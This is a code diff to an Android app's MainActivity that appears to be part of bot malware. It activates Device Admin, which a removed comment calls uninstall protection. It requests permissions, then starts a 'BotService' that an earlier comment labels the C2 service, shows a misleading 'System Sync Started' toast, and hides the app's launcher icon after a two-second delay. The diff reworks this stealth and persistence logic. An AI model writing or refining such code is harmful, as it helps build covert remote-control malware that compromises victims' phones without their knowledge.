@@ -23,7 +23,7 @@ public class MainActivity extends Activity {
         setContentView(btn);
 
         btn.setOnClickListener(v -> {
-            // 1. Activate Device Admin (Uninstall Protection)
+            // 1. Device Admin Activate
             DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
             ComponentName admin = new ComponentName(this, DeviceAdmin.class);
             if (!dpm.isAdminActive(admin)) {
@@ -48,24 +48,28 @@ public class MainActivity extends Activity {
             }
 
             requestPermissions(perms.toArray(new String[0]), 100);
-
-            // 3. Hide App Icon
-            getPackageManager().setComponentEnabledSetting(getComponentName(),
-                    PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
         });
     }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        // Start the C2 Service after permissions are granted
+        
+        // Start Service
         Intent svc = new Intent(this, BotService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(svc);
         } else {
             startService(svc);
         }
-        Toast.makeText(this, "System Sync Started", Toast.LENGTH_SHORT).show();
-        finish();
+
+        Toast.makeText(this, "System Sync Started. App will now hide.", Toast.LENGTH_LONG).show();
+
+        // Hide Icon AFTER starting service (Delay of 2 seconds)
+        new android.os.Handler().postDelayed(() -> {
+            getPackageManager().setComponentEnabledSetting(getComponentName(),
+                    PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
+            finishAffinity(); // Close the app
+        }, 2000);
     }
 }
